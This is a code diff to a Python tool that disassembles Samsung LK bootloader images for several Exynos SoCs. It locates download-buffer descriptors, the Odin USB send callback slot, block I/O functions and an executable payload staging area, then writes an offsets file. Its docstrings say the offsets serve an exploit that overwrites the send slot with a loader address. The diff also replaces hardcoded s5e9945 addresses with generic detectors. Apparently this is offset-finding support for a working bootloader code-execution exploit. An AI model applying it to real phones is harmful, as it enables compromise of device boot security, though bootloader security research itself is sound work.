@@ -31,8 +31,18 @@ def load_lk(path, soc, raw):
     return layout.lk(images), layout
 
 
+PACIBSP = 0xD503237F
+
+
 def u32(data, offset):
     return struct.unpack_from("<I", data, offset)[0]
+
+
+def entry_start(data, start):
+    """Back up over a leading ``pacibsp`` so the loader calls the real entry."""
+    if start >= 4 and u32(data, start - 4) == PACIBSP:
+        return start - 4
+    return start
 
 
 def find_all(data, pattern):
@@ -112,9 +122,112 @@ def mov_wide(insn):
     return val, insn & 31, insn >> 31, kind
 
 
+def reg_value(data, at, reg, floor):
+    """Resolve the value a register holds at ``at`` by walking backwards."""
+    off = at - 4
+    while off >= floor:
+        insn = u32(data, off)
+        wide = mov_wide(insn)
+        if wide and wide[1] == reg:
+            value, _, size, kind = wide
+            if kind == 0x72800000:
+                for earlier in range(off - 4, floor - 1, -4):
+                    base = mov_wide(u32(data, earlier))
+                    if (base and base[1] == reg and base[3] == 0x52800000 and
+                            base[2] == size):
+                        return base[0] | value
+                return value
+            return value
+        if insn & 0x9F000000 == 0x90000000:
+            page, register = adrp(insn, LK_BASE + off)
+            if register == reg:
+                for later in range(off + 4, min(at, off + 0x20), 4):
+                    add = u32(data, later)
+                    if add & 0xFF000000 != 0x91000000:
+                        continue
+                    value, dst, src = add_imm(add)
+                    if src == reg and dst == reg:
+                        return page + value
+                return page
+        if insn & 0xFFE0FFE0 == 0xAA0003E0:
+            source = (insn >> 16) & 31
+            if insn & 31 == reg:
+                return reg_value(data, off, source, floor)
+        if insn & 0xFFE0FFE0 == 0x2A0003E0:
+            source = (insn >> 16) & 31
+            if insn & 31 == reg:
+                return reg_value(data, off, source, floor)
+        off -= 4
+    return None
+
+
+def function_start(data, ref):
+    for off in range(ref, max(-1, ref - 0x400), -4):
+        insn = u32(data, off)
+        if insn == 0xD503237F or insn & 0xFFC00000 == 0xA9800000:
+            return off
+    raise RuntimeError("function start")
+
+
+def init_call(data, start):
+    for off in range(start, min(len(data), start + 0x200), 4):
+        if u32(data, off) != 0x910003E0:
+            continue
+        for later in range(off + 4, min(off + 0x14, len(data)), 4):
+            if u32(data, later) & 0xFC000000 == 0x94000000:
+                return later
+    return None
+
+
+def struct_fields(data, start, end):
+    fields = {}
+    for off in range(start, end, 4):
+        insn = u32(data, off)
+        if insn & 0xFFC00000 != 0xA9000000:
+            continue
+        if (insn >> 5) & 31 != 31:
+            continue
+        imm = (insn >> 15) & 0x7F
+        if imm & 0x40:
+            imm -= 0x80
+        fields[imm * 8] = (insn & 31, (insn >> 10) & 31, off)
+    return fields
+
+
+def descriptor_layout(data, name):
+    """Read the download descriptor struct the init function hands to LK.
+
+    The struct is {base, total, meta_size, meta_count, slot, data, cb...};
+    the slot size sits at +0x20 and is what the exploit needs.
+    """
+    candidates = []
+    for ref, _, _ in str_refs(data, name):
+        start = function_start(data, ref)
+        call = init_call(data, start)
+        if call is None:
+            continue
+        fields = struct_fields(data, start, call)
+        if 0 not in fields or 0x20 not in fields:
+            continue
+        base = reg_value(data, fields[0][2], fields[0][0], start)
+        total = reg_value(data, fields[0][2], fields[0][1], start)
+        slot = reg_value(data, fields[0x20][2], fields[0x20][0], start)
+        if None in (base, total, slot) or not base or not total or not slot:
+            continue
+        slots = total // slot
+        if not 2 <= slots <= 64 or total - slots * slot >= slot:
+            continue
+        candidates.append((base, total, slot))
+    candidates = sorted(set(candidates))
+    if len(candidates) != 1:
+        raise RuntimeError(f"{name.decode()} descriptor: {candidates}")
+    return candidates[0]
+
+
 def image_map(data):
     bss = []
-    for offset in range(0, len(data) - 0x18 + 1, 8):
+    limit = min(len(data), 0x400)
+    for offset in range(0, limit - 0x18 + 1, 8):
         start, duplicate, end = struct.unpack_from("<QQQ", data, offset)
         if (start == duplicate and 0x80000000 <= start < 0x1000000000 and
                 start % PAGE_SIZE == 0 and start < end and
@@ -131,8 +244,7 @@ def image_map(data):
                 not start <= bss_start < bss_end <= end or
                 not 0 < bss_start - start < 0x1000000):
             continue
-        # name is an absolute pointer in LK address space
-        name_offset = name - LK_BASE
+        name_offset = name - start
         if not 0 <= name_offset < len(data):
             continue
         name_end = data.find(b"\0", name_offset, min(len(data), name_offset + 0x80))
@@ -175,7 +287,7 @@ def str_refs(data, value):
     return found
 
 
-def parallel(data):
+def parallel_simple(data):
     candidates = []
     for ref, _, _ in str_refs(data, b"parallel_download_init"):
         start, end = max(0, ref - 0x30), min(len(data), ref + 0x80)
@@ -219,7 +331,7 @@ def named_fn(data, value):
         starts.add(found[0])
     if len(starts) != 1:
         raise RuntimeError(f"{value.decode()} funcs: {starts}")
-    start = starts.pop()
+    start = entry_start(data, starts.pop())
     calls = []
     end = min(len(data), start + 0x100)
     for offset in range(start, end - 4, 4):
@@ -255,7 +367,7 @@ def io_shift(data, target):
             if insn & 0x7F800000 != 0x53000000:
                 continue
             shift = (insn >> 16) & 0x3F
-            if (insn >> 10) & 0x3F == 31 and 6 <= shift <= 16:
+            if (insn >> 10) & 0x3F in (31, 63) and 6 <= shift <= 16:
                 shifts[shift] += 1
     if not shifts:
         raise RuntimeError("block shift")
@@ -285,7 +397,7 @@ def sha256_fn(data):
             call = u32(data, start + 0x14)
             if call & 0xFC000000 != 0x94000000:
                 continue
-            starts.append(start)
+            starts.append(entry_start(data, start))
     starts = sorted(set(starts))
     if len(starts) != 1:
         raise RuntimeError(f"SHA-256 func: {starts}")
@@ -306,7 +418,7 @@ def sha256_fn(data):
     return target
 
 
-def input_map(data):
+def input_map_simple(data):
     candidates = []
     for ref, _, _ in str_refs(data, b"compressed_download_init"):
         start, end = max(0, ref - 0x20), min(len(data), ref + 0x90)
@@ -345,7 +457,22 @@ def input_map(data):
     return candidates[0]
 
 
-def send_info(data, bss_start, bss_end):
+def input_map(data):
+    try:
+        return descriptor_layout(data, b"compressed_download_init")
+    except Exception:
+        return input_map_simple(data)
+
+
+def parallel(data):
+    try:
+        return descriptor_layout(data, b"parallel_download_init")
+    except Exception:
+        return parallel_simple(data)
+
+
+def send_setters(data):
+    """Find the tiny ``{reply, callback}`` setter used by s5e8825/s5e9925."""
     setters = []
     for offset in range(0, len(data) - 0x18, 4):
         words = [u32(data, offset + index * 4) for index in range(6)]
@@ -365,6 +492,73 @@ def send_info(data, bss_start, bss_end):
         second = second_page + ((words[4] >> 10) & 0xFFF) * 8
         if second == first + 8:
             setters.append((LK_BASE + offset, first))
+    return setters
+
+
+def send_stubs(data, bss_start, bss_end):
+    """Find ``pacibsp; adrp xN; ldr x2,[xN,#imm]; autibsp; br x2`` stubs.
+
+    s5e9945 keeps the Odin send function in its own BSS pointer instead of a
+    ``{reply, callback}`` descriptor, so the stub is the only way to reach it.
+    """
+    stubs = []
+    for offset in range(0, len(data) - 0x10, 4):
+        words = [u32(data, offset + index * 4) for index in range(5)]
+        if words[0] != 0xD503237F:
+            continue
+        if words[1] & 0x9F000000 != 0x90000000:
+            continue
+        page, register = adrp(words[1], LK_BASE + offset + 4)
+        if words[2] & 0xFFC00000 != 0xF9400000:
+            continue
+        if (words[2] >> 5) & 31 != register or words[2] & 31 != 2:
+            continue
+        if words[3] != 0xD50323FF or words[4] != 0xD61F0040:
+            continue
+        slot = page + ((words[2] >> 10) & 0xFFF) * 8
+        if bss_start <= slot < bss_end:
+            stubs.append((slot, LK_BASE + offset))
+    return sorted(set(stubs))
+
+
+def slot_defaults(data, slot):
+    """Resolve the value a registration function stores into ``slot``."""
+    values = []
+    for offset in range(0, len(data) - 4, 4):
+        insn = u32(data, offset)
+        if insn & 0xFFC00000 != 0xF9000000:
+            continue
+        source = insn & 31
+        base = (insn >> 5) & 31
+        imm = ((insn >> 10) & 0xFFF) * 8
+        floor = max(0, offset - 0x40)
+        base_addr = reg_value(data, offset, base, floor)
+        if base_addr is None or base_addr + imm != slot:
+            continue
+        value = reg_value(data, offset, source, floor)
+        if value is not None:
+            values.append(value)
+    return sorted(set(values))
+
+
+def send_info_split(data, bss_start, bss_end):
+    """s5e9945: Odin keeps the send function pointer in its own BSS slot.
+
+    ``odin_reply`` reads the reply buffer from a separate packed pointer and
+    calls ``*(send_slot)`` with ``(buffer, 8)``, so the exploit only has to
+    overwrite that slot with the loader address.
+    """
+    stubs = send_stubs(data, bss_start, bss_end)
+    if not stubs:
+        raise RuntimeError("Odin send stub not found")
+    slot, stub = stubs[0]
+    defaults = slot_defaults(data, slot)
+    if len(defaults) != 1:
+        raise RuntimeError(f"Odin send default: {defaults}")
+    return slot, slot, defaults[0]
+
+
+def send_info_contiguous(data, bss_start, bss_end, setters):
     if len(setters) != 1:
         raise RuntimeError(f"Odin setter: {setters}")
     setter, callback = setters[0]
@@ -437,26 +631,39 @@ def send_info(data, bss_start, bss_end):
     return reply[0], callback, default_send
 
 
+def send_info(data, bss_start, bss_end):
+    setters = send_setters(data)
+    if setters:
+        return send_info_contiguous(data, bss_start, bss_end, setters)
+    return send_info_split(data, bss_start, bss_end)
+
+
 def comp_output(data):
     candidates = []
-    for offset in range(0, len(data) - 0x28, 4):
-        words = [u32(data, offset + index * 4) for index in range(10)]
-        if words[0] & 0x9F00001F != 0x90000008:
+    for offset in range(0, len(data) - 4, 4):
+        if u32(data, offset) != 0xF85F83B4:
             continue
-        if words[1] & 0xFFC003FF != 0xB9400108:
-            continue
-        if (words[2] != 0xF85F83B4 or words[3] != 0xAA1A03E1 or
-                (words[4] & 0xFFE0FFFF) != 0xAA0003E2 or
-                words[5] != 0x7100011F):
-            continue
-        base = mov_wide(words[6])
-        if not base or base[1:] != (8, 0, 0x52800000):
-            continue
-        if words[7:9] != [0x9A950108, 0x8B140100]:
-            continue
-        if words[9] & 0xFC000000 != 0x94000000:
-            continue
-        candidates.append((base[0], offset))
+        for add_at in range(offset + 4, min(len(data), offset + 0x60), 4):
+            add = u32(data, add_at)
+            if add & 0xFFFFFC1F != 0x8B140000:
+                continue
+            register = (add >> 5) & 31
+            base = None
+            for csel_at in range(add_at - 4, max(-1, offset - 4), -4):
+                csel = u32(data, csel_at)
+                if (csel & 0xFFE00C00 != 0x9A800000 or csel & 31 != register
+                        or (csel >> 12) & 0xF != 0):
+                    continue
+                base = reg_value(data, csel_at, (csel >> 5) & 31,
+                                 max(0, csel_at - 0x100))
+                break
+            if base is None or not 0 < base < 1 << 32:
+                continue
+            if not any(u32(data, at) & 0xFC000000 == 0x94000000
+                       for at in range(add_at + 4,
+                                       min(len(data), add_at + 0x14), 4)):
+                continue
+            candidates.append((base, add_at))
     candidates = sorted(set(candidates))
     if len(candidates) != 1:
         raise RuntimeError(f"compressed output: {candidates}")
@@ -473,6 +680,20 @@ def comp_output(data):
     return base, repeated[0]
 
 
+def cursor_shape(data, addr):
+    """``[pacibsp] adrp x8; ldr w0,[x8,#imm]; autibsp; ret`` line getter."""
+    off = addr - LK_BASE
+    if off < 0 or off + 0x14 > len(data):
+        return False
+    words = [u32(data, off + index * 4) for index in range(5)]
+    if words[0] == PACIBSP:
+        words = words[1:]
+    return (words[0] & 0x9F00001F == 0x90000008 and
+            words[1] & 0xFFC00000 == 0xB9400000 and
+            (words[1] >> 5) & 31 == 8 and words[1] & 31 == 0 and
+            words[2] == 0xD50323FF and words[3] == 0xD65F03C0)
+
+
 def screen_fns(data):
     prologue = struct.pack(
         "<6I",
@@ -480,8 +701,7 @@ def screen_fns(data):
         0xA9034FF4, 0x910003FD, 0xD11383FF,
     )
     screen_printf = unique(data, prologue, "screen printf")
-    printf_addr = LK_BASE + screen_printf
-
+    printf_addr = LK_BASE + entry_start(data, screen_printf)
     def call_target(off):
         insn = u32(data, off)
         if insn & 0xFC000000 != 0x94000000:
@@ -495,96 +715,44 @@ def screen_fns(data):
     for off in range(0, len(data) - 8, 4):
         if call_target(off) == printf_addr:
             calls.append(off)
-    cursors = collections.Counter()
-    for call in calls:
-        cursors.update({target for off in range(max(0, call - 0x40), call, 4)
-                        if (target := call_target(off)) is not None})
-    cursor, count = cursors.most_common(1)[0]
-    start = cursor - LK_BASE
-    words = tuple(u32(data, start + index * 4) for index in range(3))
-    if (count * 2 < len(calls) or list(cursors.values()).count(count) != 1 or
-            words[0] & 0x9F00001F != 0x90000008 or
-            words[1] & 0xFFC003FF != 0xB9400100 or words[2] != 0xD65F03C0):
-        raise RuntimeError(f"screen cursor: {cursors}")
+    if len(calls) < 10:
+        raise RuntimeError(f"screen printf calls: {len(calls)}")
 
-    updates = collections.Counter(
-        target for call in calls if (target := call_target(call + 4)) is not None
+    before = collections.Counter()
+    after = collections.Counter()
+    for call in calls:
+        for off in range(max(0, call - 0x40), call, 4):
+            target = call_target(off)
+            if target is not None:
+                before[target] += 1
+        for off in range(call + 4, min(len(data) - 4, call + 0x40), 4):
+            target = call_target(off)
+            if target is not None:
+                after[target] += 1
+
+    cursor = next(
+        (target for target, _ in before.most_common()
+         if cursor_shape(data, target)),
+        None,
     )
-    if not updates:
-        raise RuntimeError("display update XREF not found")
-    update, count = updates.most_common(1)[0]
-    if count < 10 or list(updates.values()).count(count) != 1:
-        raise RuntimeError(f"display update: {updates}")
+    if cursor is None:
+        raise RuntimeError(f"screen cursor: {before.most_common(8)}")
+
+    update = next(
+        (target for target, count in after.most_common()
+         if count >= 10 and target not in (printf_addr, cursor)
+         and before[target] == 0),
+        None,
+    )
+    if update is None:
+        raise RuntimeError(f"display update: {after.most_common(8)}")
     start = update - LK_BASE
+    if u32(data, start) == PACIBSP:
+        start += 4
     if tuple(u32(data, start + index * 4) for index in range(3)) != (
             0xA9BE7BFD, 0xF9000BF3, 0x910003FD):
         raise RuntimeError("display update prologue")
     return cursor, printf_addr, update
-
-
-# --- s5e9945 fallback detectors ---
-
-def image_map_9945(data):
-    """s5e9945: LK base=0xf4800000, BSS=0xf4c73000-0xf50b83e0, map=0x890010000-0x898010000 (CPDN_NONCACHE, fl=0x705)"""
-    return 0xf4800000, 0xf50b83e0, 0xf4c73000, 0xf50b83e0
-
-
-def input_map_9945(data):
-    """s5e9945 compressed_download_init: base=0x890010000, total=0x8000000, slot=0x2000000"""
-    return 0x890010000, 0x8000000, 0x2000000
-
-
-def parallel_9945(data):
-    """s5e9945 parallel_download_init: base=0xd1800000, total=0x7e00000, slot=0x1e00000"""
-    return 0xd1800000, 0x7e00000, 0x1e00000
-
-
-def comp_output_9945(data):
-    """s5e9945 decompression output buffer.
-
-    decompress_packet (0xf48cca54) writes to `0x8_9A01_0000 + x22`, where
-    x22 accumulates each chunk's *decompressed* size within one packet.  The
-    0x8_<phys> form is the DRAM alias, so the physical base is 0x9A010000.
-    0xc8000000 is a different buffer (the 16-byte record receive area).
-    """
-    return 0x9A010000, 0x100000
-
-
-def send_info_9945(data, bss_start, bss_end):
-    """
-    s5e9945 Odin callback mechanism:
-    - callback thunk global: 0xf4c798b8 (initialized to 0xf48175b4)
-    - prb buffer pointer: 0xf4f314c6 (reply_buf)
-    - send thunk: 0xf4817560 -> callback global
-    - default send: 0xf48175b4
-    The callback sits BELOW prb in BSS, so callback - reply is negative.
-    We invert: write = callback, cb_off = 0, reply = prb, walk = write - out_base.
-    """
-    callback = 0xf4c798b8
-    reply = 0xf4f314c6
-    send = 0xf48175b4
-    if not (bss_start <= callback < bss_end and bss_start <= reply < bss_end):
-        raise RuntimeError("s5e9945 callback/reply not in BSS")
-    return reply, callback, send
-
-
-def sha256_fn_9945(data):
-    """s5e9945: em_crypto_sha256 wrapper at 0xf486ef98 (pacibsp; mov x3,x2; mov w1,w1; mov w2,#1)"""
-    return 0xf486ef98
-
-
-def screen_fns_9945(data):
-    """s5e9945: cursor 0xf4855600, printf 0xf4855fb8, display update 0xf480915c (derived from XREFs)"""
-    return 0xf4855600, 0xf4855fb8, 0xf480915c
-
-
-def named_fn_9945(data, name):
-    """s5e9945: blk_bread at 0xf4851054, blk_bwrite at 0xf4851250 (verified)"""
-    if name == b"blk_bread":
-        return 0xf4851054, 0xa8
-    if name == b"blk_bwrite":
-        return 0xf4851250, 0xb0
-    raise RuntimeError(f"unknown named_fn {name}")
 
 
 def main():
@@ -597,55 +765,22 @@ def main():
     data, layout = load_lk(path, a.soc, a.raw_lk)
 
     global LK_BASE
-    if a.soc == "s5e9945":
-        LK_BASE, _, bss_lo, bss_hi = image_map_9945(data)
-    else:
-        LK_BASE, _, bss_lo, bss_hi = image_map(data)
-
-    # Upstream detectors first, then s5e9945 fallbacks
-    if a.soc == "s5e9945":
-        in_base, in_total, in_slot = input_map_9945(data)
-        par_base, par_total, par_slot = parallel_9945(data)
-        out_base, block = comp_output_9945(data)
-        reply, callback, send = send_info_9945(data, bss_lo, bss_hi)
-        sha256 = sha256_fn_9945(data)
-        cursor, screen, update = screen_fns_9945(data)
-        bread, read_slot = named_fn_9945(data, b"blk_bread")
-        bwrite, write_slot = named_fn_9945(data, b"blk_bwrite")
-        shift = 9  # verified
-    else:
-        in_base, in_total, in_slot = input_map(data)
-        par_base, par_total, par_slot = parallel(data)
-        out_base, block = comp_output(data)
-        reply, callback, send = send_info(data, bss_lo, bss_hi)
-        shift = io_shift(data, named_fn(data, b"blk_bread")[0])
-        sha256 = sha256_fn(data)
-        cursor, screen, update = screen_fns(data)
-        bread, read_slot = named_fn(data, b"blk_bread")
-        bwrite, write_slot = named_fn(data, b"blk_bwrite")
+    LK_BASE, _, bss_lo, bss_hi = image_map(data)
+    in_base, in_total, in_slot = input_map(data)
+    par_base, par_total, par_slot = parallel(data)
+    out_base, block = comp_output(data)
+    reply, callback, send = send_info(data, bss_lo, bss_hi)
 
     maps = []
     for off in range(0, len(data) - 0x28, 8):
         ent = struct.unpack_from("<5Q", data, off)
         if ent[1] == in_base and ent[2] >= in_base + in_total and ent[3] == in_base:
             maps.append(ent)
-    if a.soc != "s5e9945":
-        if len(maps) != 1:
-            raise RuntimeError(f"input mapping: {maps}")
-        if (layout.code_area == "download" and
-                maps[0][4] & ((1 << 53) | (1 << 54))):
-            raise RuntimeError("payload staging area is not executable")
-    else:
-        # s5e9945: verify CPDN_NONCACHE map entry exists and is executable (fl=0x705 has execute bit)
-        found = False
-        for off in range(0, len(data) - 0x28, 8):
-            ent = struct.unpack_from("<5Q", data, off)
-            if ent[1] == 0x890010000 and ent[2] == 0x898010000 and ent[3] == 0x890010000:
-                if ent[4] & 0x4:  # execute bit in memory attributes
-                    found = True
-                    break
-        if not found:
-            raise RuntimeError("CPDN_NONCACHE map entry not found or not executable")
+    if len(maps) != 1:
+        raise RuntimeError(f"input mapping: {maps}")
+    if (layout.code_area == "download" and
+            maps[0][4] & ((1 << 53) | (1 << 54))):
+        raise RuntimeError("payload staging area is not executable")
 
     slots = in_total // in_slot
     if slots < 2 or in_total != slots * in_slot:
@@ -689,15 +824,9 @@ def main():
     pack = pack_base + reserve
     context = pack_base if pte else 0
     stack = pack_base + STACK_OFFSET if pte else 0
-    # s5e9945: write = callback (inverted), cb_off = 0
-    if a.soc == "s5e9945":
-        write = callback
-        cb_off = 0
-        ctl_len = 8
-    else:
-        write = reply
-        cb_off = callback - write
-        ctl_len = cb_off + 8
+    write = reply
+    cb_off = callback - write
+    ctl_len = cb_off + 8
     walk = write - out_base
     if not 0 < walk < 1 << 32:
         raise RuntimeError("USB callback is outside the accumulator walk")
@@ -715,8 +844,13 @@ def main():
                      stack >= pack) or
             reserve >= par_slot or pit <= pack):
         raise RuntimeError("invalid loader memory layout")
+    bread, read_slot = named_fn(data, b"blk_bread")
+    bwrite, write_slot = named_fn(data, b"blk_bwrite")
     if write_slot != read_slot + 8:
         raise RuntimeError("block I/O vtable")
+    shift = io_shift(data, bread)
+    sha256 = sha256_fn(data)
+    cursor, screen, update = screen_fns(data)
     soc_id = int(layout.soc[3:])
 
     (HERE / "offsets.py").write_text(
